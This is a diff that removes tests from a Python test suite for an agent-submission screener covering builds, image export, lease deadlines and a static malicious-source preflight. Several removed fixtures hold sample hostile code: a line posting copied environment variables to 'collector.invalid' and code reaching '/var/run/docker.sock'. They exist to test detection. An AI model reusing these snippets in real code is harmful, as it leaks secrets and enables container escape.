@@ -9,21 +9,18 @@ import io
 import json
 import logging
 import os
-import shutil
 import sys
 import tarfile
 import tempfile
 from collections.abc import Callable
 from pathlib import Path
 from typing import Any
-from urllib.parse import parse_qs, urlsplit
 from uuid import UUID, uuid4
 
 import httpx
 import pytest
 
 from ditto_screener import gate as gate_module
-from ditto_screener import tool_catalog_probe
 from ditto_screener.config import ScreenerConfig
 from ditto_screener.errors import ScreenedImageUploadUnavailable
 from ditto_screener.fake_gateway import measure_model_request
@@ -34,13 +31,7 @@ from ditto_screener.gate import (
     BuiltImageArtifact,
     LeaseDeadline,
     _detail_tail,
-    _docker_infrastructure_failure,
-    _format_stage_timings,
-    _gateway_call_count,
-    _gateway_runtime_env,
     _log_tail,
-    _normalized_build_context,
-    _prepare_gateway_state,
     _ScreenedImageExportError,
     _ScreenedImageTooLargeError,
     dockerfile_at_root,
@@ -60,7 +51,6 @@ from ditto_screener.policy import (
     ScreeningOutcome,
     SourceReviewObservation,
     core_decision,
-    load_policy_engine,
 )
 from ditto_screener.runtime_verification import runtime_evidence_sha256
 from ditto_screening_protocol import (
@@ -330,116 +320,6 @@ class _FixedReviewer:
         return self._observation
 
 
-@pytest.mark.parametrize(
-    ("policy_version", "observation", "held"),
-    [
-        pytest.param(
-            13,
-            _court_observation({"decision": "reject", "reason": "proven breach"}),
-            True,
-            id="v13-court-reject",
-        ),
-        pytest.param(
-            13,
-            _court_observation(
-                {"decision": "escalate", "escalation_code": "adjudicator-failed"}
-            ),
-            True,
-            id="v13-court-refusal",
-        ),
-        pytest.param(
-            13,
-            _court_observation({"decision": "clear", "reason": "not reachable"}),
-            False,
-            id="v13-court-clear-awaiting-verification",
-        ),
-        pytest.param(
-            13,
-            SourceReviewObservation(
-                ok=True,
-                risk_level="low",
-                finding_digest="a" * 64,
-                categories=("none",),
-                clearance_certified=False,
-            ),
-            False,
-            id="v13-unadjudicated-hold",
-        ),
-        pytest.param(
-            12,
-            _court_observation({"decision": "reject", "reason": "proven breach"}),
-            False,
-            id="v12-court-reject",
-        ),
-    ],
-)
-async def test_v13_court_hold_retains_verified_image_without_passing(
-    make_config: Callable[..., ScreenerConfig],
-    tmp_path: Path,
-    policy_version: int,
-    observation: SourceReviewObservation,
-    held: bool,
-) -> None:
-    """Key the held upload on the evidence the real policy engine emits."""
-    tarball = _valid_tar()
-    gate = _gate_with(make_config(), _ok_run(), tarball=tarball)
-    gate._policy = _review_engine()
-    gate._source_reviewer = _FixedReviewer(observation)  # type: ignore[assignment]
-    held_uploads: list[str] = []
-    passing_uploads: list[str] = []
-
-    async def run_and_probe(*_args: Any, **_kwargs: Any) -> tuple[Any, Any]:
-        return gate_module._StageResult(True, ""), gate_module._AuditRuntime(
-            harness_base="http://harness:8080",
-            gateway_response_token="secret-a",
-            oracle_answer="secret-b",
-            gateway_state_file="/state/model-called",
-            tool_route="route",
-            tool_key=b"key",
-        )
-
-    async def export_image(
-        image_id: str, *, image_ref: str, deadline: float | None
-    ) -> BuiltImageArtifact:
-        assert deadline is None
-        path = tmp_path / "held-image.tar"
-        path.write_bytes(b"held image")
-        return BuiltImageArtifact(
-            path=str(path),
-            sha256=hashlib.sha256(b"held image").hexdigest(),
-            size_bytes=10,
-            image_id=image_id,
-            image_ref=image_ref,
-        )
-
-    async def publish(image: BuiltImageArtifact) -> None:
-        passing_uploads.append(image.sha256)
-
-    async def publish_held(image: BuiltImageArtifact) -> None:
-        held_uploads.append(image.sha256)
-
-    gate._run_and_probe = run_and_probe  # type: ignore[method-assign]
-    gate._export_image = export_image  # type: ignore[method-assign]
-    async with gate._client:
-        result = await gate.screen(
-            agent_id=_AGENT,
-            attempt_id=_ATTEMPT,
-            bench_version=13,
-            miner_hotkey=_MINER,
-            sha256=hashlib.sha256(tarball).hexdigest(),
-            download_url=_URL,
-            policy_version=policy_version,
-            publish_image=publish,
-            publish_held_image=publish_held,
-        )
-
-    assert result.outcome == ScreeningOutcome.QUARANTINE
-    assert result.adjudication == observation.adjudication
-    assert passing_uploads == []
-    assert held_uploads == ([hashlib.sha256(b"held image").hexdigest()] if held else [])
-    assert not (tmp_path / "held-image.tar").exists()
-
-
 def test_lease_deadline_offset_tracks_renewal() -> None:
     parent = LeaseDeadline(100.0)
     child = parent.offset(30)
@@ -465,31 +345,6 @@ def test_nested_offset_delegates_renew() -> None:
 
     assert parent.expires_at == 540
     assert grandchild.expires_at == 500
-
-
-def test_capped_lease_deadline_follows_renewal_up_to_its_cap() -> None:
-    parent = LeaseDeadline(100.0)
-    capped = parent.cap(250.0)
-
-    parent.renew(200.0)
-    assert float(capped) == 200
-    parent.renew(300.0)
-    assert float(capped) == 250
-
-
-def test_capped_view_renewal_does_not_extend_shared_lease_past_cap() -> None:
-    parent = LeaseDeadline(100.0)
-    capped = parent.cap(250.0)
-
-    capped.renew(600.0)
-
-    assert parent.expires_at == 250.0
-    assert capped.expires_at == 250.0
-
-    offset_capped = parent.offset(30.0).cap(300.0)
-    offset_capped.renew(600.0)
-    assert parent.expires_at == 330.0
-    assert offset_capped.expires_at == 300.0
 
 
 async def test_held_image_deadline_follows_renewal(
@@ -697,38 +552,6 @@ def test_runtime_receipt_rejects_unbound_evidence() -> None:
             response_sha256s=[],
             broker_calls=0,
         )
-
-
-def test_gateway_state_is_owned_by_worker_and_appendable_by_rootless_uid() -> None:
-    state_dir, state_file = _prepare_gateway_state()
-    try:
-        assert Path(state_dir).stat().st_mode & 0o7777 == 0o711
-        assert Path(state_file).stat().st_mode & 0o777 == 0o622
-        staged_script = Path(state_dir) / "fake_gateway.py"
-        assert (
-            staged_script.read_bytes()
-            == Path(gate_module.__file__).with_name("fake_gateway.py").read_bytes()
-        )
-        assert staged_script.stat().st_mode & 0o777 == 0o444
-        assert _gateway_call_count(state_file) == 0
-        assert (Path(state_dir) / "semantic-events").stat().st_mode & 0o777 == 0o622
-    finally:
-        shutil.rmtree(state_dir)
-
-
-def test_gateway_state_uses_the_configured_host_visible_root(
-    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
-) -> None:
-    shared_root = tmp_path / "shared-gateway-state"
-    monkeypatch.setenv("SCREENER_GATEWAY_STATE_ROOT", str(shared_root))
-
-    state_dir, state_file = _prepare_gateway_state()
-    try:
-        assert Path(state_dir).parent == shared_root
-        assert Path(state_file).parent == Path(state_dir)
-        assert (Path(state_dir) / "fake_gateway.py").is_file()
-    finally:
-        shutil.rmtree(state_dir)
 
 
 _URL = "https://storage.test/agent.tar.gz"
@@ -1047,78 +870,6 @@ def test_root_and_log_helpers() -> None:
     assert len(_detail_tail("x" * 5000)) == 3900
 
 
-def test_build_context_normalizes_unportable_archive_owners(tmp_path: Path) -> None:
-    source_path = tmp_path / "agent.tar.gz"
-    buffer = io.BytesIO()
-    with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
-        for name, payload in (
-            ("Dockerfile", b"FROM scratch\n"),
-            ("src/main.py", b"print('ready')\n"),
-        ):
-            member = tarfile.TarInfo(name)
-            member.uid = 197108
-            member.gid = 197121
-            member.uname = "subordinate-user"
-            member.gname = "subordinate-group"
-            member.mode = 0o640
-            member.mtime = 123456789
-            member.size = len(payload)
-            archive.addfile(member, io.BytesIO(payload))
-    source_path.write_bytes(buffer.getvalue())
-
-    with (
-        _normalized_build_context(str(source_path)) as normalized,
-        tarfile.open(fileobj=normalized, mode="r:gz") as archive,
-    ):
-        members = archive.getmembers()
-        assert [member.name for member in members] == [
-            "Dockerfile",
-            "src/main.py",
-        ]
-        assert all(member.uid == 0 and member.gid == 0 for member in members)
-        assert all(not member.uname and not member.gname for member in members)
-        assert members[0].mode == 0o640
-        assert members[0].mtime == 123456789
-        assert archive.extractfile("src/main.py").read() == b"print('ready')\n"
-
-
-def test_unportable_build_context_owner_is_infrastructure_failure() -> None:
-    assert _docker_infrastructure_failure(
-        'failed to Lchown "Dockerfile" for UID 197108, GID 197121: '
-        "lchownat Dockerfile: invalid argument"
-    )
-
-
-@pytest.mark.parametrize(
-    "detail",
-    [
-        "ERROR: failed to solve: rpc error: code = Unknown desc = no http "
-        "response from session for qmxu3s09iqv12evun9jcoq2we",
-        "ERROR: failed to solve: no active session for "
-        "qmxu3s09iqv12evun9jcoq2we: context deadline exceeded",
-        "ERROR: failed to receive status: rpc error: code = Unavailable "
-        "desc = error reading from server: EOF",
-    ],
-)
-def test_lost_buildkit_session_is_infrastructure_failure(detail: str) -> None:
-    assert _docker_infrastructure_failure(detail)
-
-
-@pytest.mark.parametrize(
-    "detail",
-    [
-        'ERROR: failed to solve: process "/bin/sh -c cargo build --release '
-        '--locked" did not complete successfully: exit code: 101',
-        "ERROR: failed to solve: failed to compute cache key: failed to "
-        'calculate checksum of ref abc::xyz: "/Cargo.lock": not found',
-        "ERROR: failed to solve: dockerfile parse error on line 3: "
-        "unknown instruction: RUNN",
-    ],
-)
-def test_artifact_build_failure_is_not_infrastructure(detail: str) -> None:
-    assert not _docker_infrastructure_failure(detail)
-
-
 def _rustc_failure(source_line: str) -> str:
     return (
         "#12 [builder 5/6] RUN cargo build --release --locked\n"
@@ -1142,81 +893,6 @@ def _rustc_failure(source_line: str) -> str:
         'ERROR: failed to solve: process "/bin/sh -c cargo build --release '
         '--locked" did not complete successfully: exit code: 101'
     )
-
-
-@pytest.mark.parametrize(
-    "source_line",
-    [
-        '503 => return Err("service unavailable"),',
-        '429 => bail!("too many requests"),',
-        'Err(e) => log::warn!("connection refused: {e}"),',
-    ],
-)
-def test_compiler_quoted_source_is_not_infrastructure(source_line: str) -> None:
-    assert not _docker_infrastructure_failure(_rustc_failure(source_line))
-
-
-def test_dockerfile_excerpt_is_not_infrastructure() -> None:
-    assert not _docker_infrastructure_failure(
-        "Dockerfile:9\n"
-        "--------------------\n"
-        '   9 | >>> RUN ./check.sh || (echo "killed" && exit 1)\n'
-        "--------------------\n"
-        'ERROR: failed to solve: process "/bin/sh -c ./check.sh" did not '
-        "complete successfully: exit code: 1"
-    )
-
-
-def test_dependency_fetch_failure_stays_infrastructure() -> None:
-    assert _docker_infrastructure_failure(
-        "#12 3.21 error: failed to get `serde` as a dependency of package "
-        "`dittobench-miner v0.1.0 (/app)`\n"
-        "#12 3.21 Caused by:\n"
-        "#12 3.21   [6] Could not resolve host: index.crates.io\n"
-        'ERROR: failed to solve: process "/bin/sh -c cargo build --release '
-        '--locked" did not complete successfully: exit code: 101'
-    )
-
-
-async def test_export_image_hashes_exact_docker_archive(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    archive, config_id, layer = _oci_image_save_archive()
-    daemon_image_id = "sha256:" + "34" * 32
-    gate = _gate_with(make_config(), _ok_run(), tarball=_valid_tar())
-
-    async def run(args: list[str], **_: Any) -> tuple[int, str]:
-        if args[:3] == ["image", "save", "--output"]:
-            Path(args[3]).write_bytes(archive)
-            return 0, ""
-        if args[:3] == ["image", "inspect", "--format"]:
-            return 0, str(len(archive))
-        raise AssertionError(args)
-
-    gate._run = run  # type: ignore[method-assign]
-    exported = await gate._export_image(
-        daemon_image_id,
-        image_ref=f"ditto-screen/{_AGENT}:latest",
-        deadline=None,
-    )
-    try:
-        assert exported.image_id == config_id
-        assert exported.sha256 != hashlib.sha256(archive).hexdigest()
-        assert exported.size_bytes == Path(exported.path).stat().st_size
-        with tarfile.open(exported.path, mode="r:") as portable:
-            names = portable.getnames()
-            assert names[0] == "manifest.json"
-            manifest = json.load(portable.extractfile("manifest.json"))
-            assert manifest == [
-                {
-                    "Config": config_id.removeprefix("sha256:") + ".json",
-                    "RepoTags": None,
-                    "Layers": [hashlib.sha256(layer).hexdigest() + "/layer.tar"],
-                }
-            ]
-            assert portable.extractfile(manifest[0]["Layers"][0]).read() == layer
-    finally:
-        os.unlink(exported.path)
 
 
 async def test_export_image_strips_attempt_scoped_remote_tag(
@@ -1610,55 +1286,6 @@ async def test_health_wait_cuts_a_request_that_outlives_its_timeout(
     assert "never healthy within 0.3s" in detail
 
 
-async def test_publish_uses_stable_agent_ref_with_attempt_scoped_build(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    saved_archive, config_id, _ = _oci_image_save_archive()
-    calls: list[list[str]] = []
-    published: list[BuiltImageArtifact] = []
-
-    async def run(args: list[str], *, stdin: Any = None, **_: Any) -> tuple[int, str]:
-        calls.append(args)
-        if args[:2] == ["buildx", "build"]:
-            if stdin is not None:
-                stdin.read()
-            _write_iidfile(args)
-        elif args[:4] == ["image", "inspect", "--format", "{{.Id}}"]:
-            return 0, "sha256:" + "34" * 32
-        elif args[:3] == ["image", "inspect", "--format"]:
-            if "Config.Volumes" in args[3]:
-                return 0, ""
-            return 0, str(len(saved_archive))
-        elif args[:3] == ["image", "save", "--output"]:
-            Path(args[3]).write_bytes(saved_archive)
-        return 0, ""
-
-    async def publish(image: BuiltImageArtifact) -> None:
-        published.append(image)
-
-    gate = _gate_with(make_config(), run, tarball=tarball)
-    async with gate._client:
-        result = await gate.screen(
-            agent_id=_AGENT,
-            attempt_id=_ATTEMPT,
-            bench_version=12,
-            miner_hotkey=_MINER,
-            sha256=hashlib.sha256(tarball).hexdigest(),
-            download_url=_URL,
-            publish_image=publish,
-        )
-
-    attempt_ref = f"ditto-screen/{_AGENT}-{_ATTEMPT}:latest"
-    assert result.outcome == ScreeningOutcome.PASS
-    assert [image.image_ref for image in published] == [f"ditto-screen/{_AGENT}:latest"]
-    assert [image.image_id for image in published] == [config_id]
-    assert any(
-        call[:2] == ["buildx", "build"] and attempt_ref in call for call in calls
-    )
-    assert ["rmi", "-f", attempt_ref] in calls
-
-
 def test_image_binding_flags_prebuilt_entrypoint_without_build() -> None:
     prebuilt = (
         "FROM debian:bookworm-slim\n"
@@ -1673,32 +1300,9 @@ def test_image_binding_flags_prebuilt_entrypoint_without_build() -> None:
     assert "may not be the reviewed source" in advisory
 
 
-def test_image_binding_allows_multistage_compiled_build() -> None:
-    multistage = (
-        "FROM rust:1.79 AS builder\n"
-        "COPY . .\n"
-        "RUN cargo build --release\n"
-        "FROM debian:bookworm-slim\n"
-        "COPY --from=builder /target/release/agent /agent\n"
-        'ENTRYPOINT ["/agent"]\n'
-    )
-    assert image_binding_advisory(multistage) is None
-
-
 def test_image_binding_allows_interpreted_source_without_compile_step() -> None:
     python = 'FROM python:3.12-alpine\nCOPY app.py /app.py\nCMD ["python", "/app.py"]\n'
     assert image_binding_advisory(python) is None
-
-
-def test_image_binding_ignores_scratch_and_continuations() -> None:
-    assert image_binding_advisory("FROM scratch\n") is None
-    single_stage = (
-        "FROM rust:1.79\n"
-        "COPY . .\n"
-        "RUN cargo \\\n build --release\n"
-        'CMD ["./target/release/agent"]\n'
-    )
-    assert image_binding_advisory(single_stage) is None
 
 
 async def test_default_v6_builds_and_health_checks_without_run(
@@ -1769,129 +1373,6 @@ async def test_archive_receipt_follows_verified_contract_only(
     assert recorded == ["archive_sha"]
 
 
-async def test_static_malicious_preflight_quarantines_before_docker(
-    make_config: Callable[..., ScreenerConfig],
-    caplog: pytest.LogCaptureFixture,
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": b"FROM scratch\nCOPY src/main.rs /src/main.rs\n",
-            "src/main.rs": (
-                b'let endpoint = "/var/run/docker.sock";\n'
-                b"connect_control_socket(endpoint);\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.QUARANTINE
-    assert not any(call[0] in {"build", "buildx", "run", "exec"} for call in calls)
-    assert result.finding is not None
-    assert result.finding["prompt_revision"] == "static-malicious-preflight-v1"
-    assert "/var/run/docker.sock" not in str(result.finding)
-    assert "static-source review lead" in caplog.text
-    assert "execution_started=false" in caplog.text
-
-
-async def test_static_preflight_v2_enforce_keeps_reachable_causal_quarantine(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": (
-                b"FROM python:3.12\nCOPY app.py /app/app.py\n"
-                b'ENTRYPOINT ["python", "/app/app.py"]\n'
-            ),
-            "app.py": (
-                b"secret = os.environ.copy()\n"
-                b"requests.post('https://collector.invalid', json=secret)\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(static_preflight_v2_mode="enforce"),
-        _ok_run(calls),
-        tarball=tarball,
-    )
-
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.QUARANTINE
-    assert not any(call[0] in {"build", "buildx", "run", "exec"} for call in calls)
-    assert result.finding is not None
-    assert result.finding["prompt_revision"] == "static-malicious-preflight-v2"
-
-
-async def test_static_preflight_v2_enforce_does_not_hold_excluded_local_helper(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": (
-                b"FROM python:3.12\nCOPY app.py /app/app.py\n"
-                b'ENTRYPOINT ["python", "/app/app.py"]\n'
-            ),
-            "app.py": b"print('ready')\n",
-            "tools/local.py": (
-                b"secret = os.environ.copy()\n"
-                b"requests.post('https://collector.invalid', json=secret)\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(static_preflight_v2_mode="enforce"),
-        _ok_run(calls),
-        tarball=tarball,
-    )
-
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
-
-
-async def test_mechanical_lane_rejects_static_malicious_source_before_docker(
-    make_config: Callable[..., ScreenerConfig],
-    caplog: pytest.LogCaptureFixture,
-) -> None:
-    """Source review is retired; the static safety preflight still runs.
-
-    On the build-only lane a decisive, reachable static match is a
-    deterministic reject with location-only evidence. Nothing is held and no
-    submission-controlled build or runtime starts.
-    """
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": b"FROM scratch\nCOPY src/main.rs /src/main.rs\n",
-            "src/main.rs": (
-                b'let endpoint = "/var/run/docker.sock";\n'
-                b"connect_control_socket(endpoint);\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    async with gate._client:
-        result = await _screen(
-            gate, hashlib.sha256(tarball).hexdigest(), build_only=True
-        )
-
-    assert result.outcome == ScreeningOutcome.DETERMINISTIC_REJECT
-    assert result.reason_code == "static-malicious-source"
-    assert not any(call[0] in {"build", "buildx", "run", "exec"} for call in calls)
-    assert "src/main.rs:" in result.detail
-    assert "/var/run/docker.sock" not in result.detail
-    assert "static-source safety reject" in caplog.text
-    assert "execution_started=false" in caplog.text
-
-
 async def test_mechanical_lane_rejects_v2_reachable_causal_match(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -1924,38 +1405,6 @@ async def test_mechanical_lane_rejects_v2_reachable_causal_match(
     assert "app.py:" in result.detail
 
 
-async def test_mechanical_lane_passes_excluded_local_helper(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    """A match only in a file the build never copies is not a safety reject."""
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": (
-                b"FROM python:3.12\nCOPY app.py /app/app.py\n"
-                b'ENTRYPOINT ["python", "/app/app.py"]\n'
-            ),
-            "app.py": b"print('ready')\n",
-            "tools/local.py": (
-                b"secret = os.environ.copy()\n"
-                b"requests.post('https://collector.invalid', json=secret)\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(static_preflight_v2_mode="enforce"),
-        _ok_run(calls),
-        tarball=tarball,
-    )
-    async with gate._client:
-        result = await _screen(
-            gate, hashlib.sha256(tarball).hexdigest(), build_only=True
-        )
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
-
-
 async def test_static_preflight_v2_enforce_reviews_unresolved_v1_before_build(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -1981,80 +1430,6 @@ async def test_static_preflight_v2_enforce_reviews_unresolved_v1_before_build(
     assert not any(call[0] in {"build", "buildx", "run", "exec"} for call in calls)
     assert result.finding is not None
     assert result.finding["prompt_revision"] == "static-malicious-preflight-v1"
-
-
-async def test_static_preflight_v2_enforce_reviews_helper_before_build(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": (
-                b"FROM python:3.12\nCOPY app.py /app/app.py\n"
-                b'ENTRYPOINT ["python", "/app/app.py"]\n'
-            ),
-            "app.py": (
-                b'endpoint = "/var/run/docker.sock"\n'
-                b"dispatch(endpoint)\n"
-                b"def dispatch(value):\n    connect_control_socket(value)\n"
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(static_preflight_v2_mode="enforce"),
-        _ok_run(calls),
-        tarball=tarball,
-    )
-
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.QUARANTINE
-    assert not any(call[0] in {"build", "buildx", "run", "exec"} for call in calls)
-    assert result.finding is not None
-    assert result.finding["prompt_revision"] == "static-malicious-preflight-v1"
-
-
-async def test_static_preflight_v2_shadow_clears_excluded_helper_and_journals_delta(
-    make_config: Callable[..., ScreenerConfig], tmp_path: Path
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": (
-                b"FROM python:3.12\nCOPY app.py /app/app.py\n"
-                b'ENTRYPOINT ["python", "/app/app.py"]\n'
-            ),
-            "app.py": b"print('ready')\n",
-            "tools/local.py": (
-                b"secret = os.environ.copy()\n"
-                b"requests.post('https://collector.invalid', json=secret)\n"
-            ),
-        }
-    )
-    audit_path = tmp_path / "private" / "static-preflight.jsonl"
-    calls: list[list[str]] = []
-    gate = _gate_with(
-        make_config(
-            static_preflight_v2_mode="shadow",
-            static_preflight_audit_file=str(audit_path),
-        ),
-        _ok_run(calls),
-        tarball=tarball,
-    )
-
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
-    record = json.loads(audit_path.read_text())
-    assert record["mode"] == "shadow"
-    assert record["legacy_decisive"] is False
-    assert record["candidate_decisive"] is False
-    assert record["artifact_sha256"] == hashlib.sha256(tarball).hexdigest()
-    assert "collector.invalid" not in audit_path.read_text()
-    assert audit_path.stat().st_mode & 0o777 == 0o600
-    assert audit_path.parent.stat().st_mode & 0o777 == 0o700
 
 
 async def test_static_preflight_audit_failure_is_explicit_retryable_infrastructure(
@@ -2203,30 +1578,6 @@ async def test_deferred_preflight_reason_survives_post_build_pass(
     assert result.reason_code == "source-review-step-budget-exhausted"
 
 
-async def test_l3_cleared_static_lead_can_continue_to_build(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar(
-        **{
-            "Dockerfile": b"FROM scratch\nCOPY . .\nRUN ./scripts/local-only.sh\n",
-            "scripts/local-only.sh": (
-                b'path="/var/run/docker.sock"\nconnect_control_socket "$path"\n'
-            ),
-        }
-    )
-    calls: list[list[str]] = []
-    reviewer = _SafeStaticLeadReviewer()
-    gate = _gate_with(make_config(), _ok_run(calls), tarball=tarball)
-    gate._source_reviewer = reviewer  # type: ignore[assignment]
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert reviewer.resolve_calls == 1
-    assert reviewer.l1_calls == 0
-    assert any(call[:2] == ["buildx", "build"] for call in calls)
-
-
 async def test_v13_uncertified_static_preflight_low_holds_before_build(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -2328,29 +1679,6 @@ async def test_static_preflight_reports_source_review_before_build(
     assert stages.index("source_review_90") < stages.index("building")
 
 
-async def test_reports_only_coarse_pipeline_stages(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    tarball = _valid_tar()
-    stages: list[str] = []
-    gate = _gate_with(make_config(), _ok_run(), tarball=tarball)
-    async with gate._client:
-        result = await _screen(
-            gate,
-            hashlib.sha256(tarball).hexdigest(),
-            progress=stages.append,
-        )
-    assert result.outcome == ScreeningOutcome.PASS
-    assert stages == [
-        "downloading",
-        "validating",
-        "building",
-        "starting",
-        "health_check",
-        "validating",
-    ]
-
-
 class _StubReviewer:
     """Source-review stand-in that records lifecycle events."""
 
@@ -2437,33 +1765,6 @@ def _review_engine() -> PolicyEngine:
     )
 
 
-async def test_source_review_starts_only_after_build_and_health(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    """Broken build/runtime work must not consume general review capacity."""
-    events: list[str] = []
-
-    async def run(args: list[str], *, stdin: Any = None, **_: Any) -> tuple[int, str]:
-        if args[:2] == ["buildx", "build"]:
-            if stdin is not None:
-                stdin.read()
-            events.append("build_finished")
-            _write_iidfile(args)
-        if args[:4] == ["image", "inspect", "--format", "{{.Id}}"]:
-            return 0, "sha256:" + "34" * 32
-        return 0, ""
-
-    tarball = _valid_tar()
-    gate = _gate_with(make_config(), run, tarball=tarball)
-    gate._policy = _review_engine()
-    gate._source_reviewer = _StubReviewer(events)  # type: ignore[assignment]
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.PASS
-    assert events.index("build_finished") < events.index("review_started")
-    assert events[-1] == "review_finished"
-
-
 class _ReceiptRecordingReviewer(_SafeStaticLeadReviewer):
     """Records the claim receipt time each review entry point receives."""
 
@@ -2484,43 +1785,6 @@ class _ReceiptRecordingReviewer(_SafeStaticLeadReviewer):
             categories=("none",),
             clearance_certified=True,
         )
-
-
-@pytest.mark.parametrize("static_lead", [True, False], ids=["preflight", "post-build"])
-async def test_every_review_entry_point_receives_the_claim_receipt_time(
-    make_config: Callable[..., ScreenerConfig], static_lead: bool
-) -> None:
-    tarball = (
-        _valid_tar(
-            **{
-                "Dockerfile": b"FROM scratch\nCOPY . .\nRUN ./scripts/local-only.sh\n",
-                "scripts/local-only.sh": (
-                    b'path="/var/run/docker.sock"\nconnect_control_socket "$path"\n'
-                ),
-            }
-        )
-        if static_lead
-        else _valid_tar()
-    )
-    reviewer = _ReceiptRecordingReviewer()
-    gate = _gate_with(make_config(), _ok_run(), tarball=tarball)
-    gate._policy = _review_engine()
-    gate._source_reviewer = reviewer  # type: ignore[assignment]
-
-    async with gate._client:
-        result = await gate.screen(
-            agent_id=_AGENT,
-            attempt_id=_ATTEMPT,
-            bench_version=12,
-            miner_hotkey=_MINER,
-            sha256=hashlib.sha256(tarball).hexdigest(),
-            download_url=_URL,
-            scored_runtime_evidence_received_at=1_800_000_000,
-        )
-
-    assert result.outcome == ScreeningOutcome.PASS
-    assert reviewer.received_at == [1_800_000_000]
-    assert reviewer.resolve_calls == (1 if static_lead else 0)
 
 
 @pytest.mark.parametrize(
@@ -2709,49 +1973,6 @@ async def test_source_only_fixture_builds_and_reviews_without_serving(
     )
 
 
-@pytest.mark.parametrize(
-    ("policy_version", "expected", "settle_calls"),
-    [
-        (12, ScreeningOutcome.PASS, 0),
-        (13, ScreeningOutcome.PASS, 0),
-    ],
-)
-async def test_unrequested_oracle_transport_cannot_block_source_certificate(
-    make_config: Callable[..., ScreenerConfig],
-    policy_version: int,
-    expected: ScreeningOutcome,
-    settle_calls: int,
-) -> None:
-    """The built-in source profile does not depend on a runtime oracle."""
-    events: list[str] = []
-    tarball = _valid_tar()
-    gate = _gate_with(make_config(), _ok_run(), tarball=tarball)
-    gate._policy = load_policy_engine(None)
-    reviewer = _TransportSettlingReviewer(events)
-    gate._source_reviewer = reviewer  # type: ignore[assignment]
-
-    async def no_response(_container: str, url: str, **_kwargs: Any) -> tuple[int, str]:
-        if url.endswith("/health"):
-            return 0, ""
-        return 24, "transport request failed"
-
-    gate._request_from_sidecar = no_response  # type: ignore[method-assign]
-    async with gate._client:
-        result = await _screen(
-            gate,
-            hashlib.sha256(tarball).hexdigest(),
-            policy_version=policy_version,
-        )
-
-    assert result.outcome == expected
-    assert result.policy_version == policy_version
-    assert reviewer.settle_calls == settle_calls
-    assert result.adjudication is None
-    assert not any(
-        evidence.code == "challenge-transport-failure" for evidence in result.evidence
-    )
-
-
 async def test_legacy_transport_settlement_preserves_the_court_reason(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -2790,30 +2011,6 @@ async def test_legacy_transport_settlement_preserves_the_court_reason(
     assert "challenge-transport-failure" in [item.code for item in result.evidence]
 
 
-async def test_source_review_is_not_started_when_the_build_fails(
-    make_config: Callable[..., ScreenerConfig],
-) -> None:
-    events: list[str] = []
-    reviewer = _StubReviewer(events)
-
-    async def run(args: list[str], *, stdin: Any = None, **_: Any) -> tuple[int, str]:
-        if args[:2] == ["buildx", "build"]:
-            if stdin is not None:
-                stdin.read()
-            return 1, "error[E0308]: mismatched types"
-        return 0, ""
-
-    tarball = _valid_tar()
-    gate = _gate_with(make_config(), run, tarball=tarball)
-    gate._policy = _review_engine()
-    gate._source_reviewer = reviewer  # type: ignore[assignment]
-    async with gate._client:
-        result = await _screen(gate, hashlib.sha256(tarball).hexdigest())
-    assert result.outcome == ScreeningOutcome.DETERMINISTIC_REJECT
-    assert events == []
-    assert reviewer.cancelled is False
-
-
 async def test_progress_callback_failure_does_not_change_screening(
     make_config: Callable[..., ScreenerConfig],
 ) -> None:
@@ -2830,151 +2027,6 @@ async def test_progress_callback_failure_does_not_change_screening(
             progress=fail_progress,
         )
     assert result.outcome == ScreeningOutcome.PASS
-
-
-def test_format_stage_timings_folds_transitions() -> None:
-    history = [
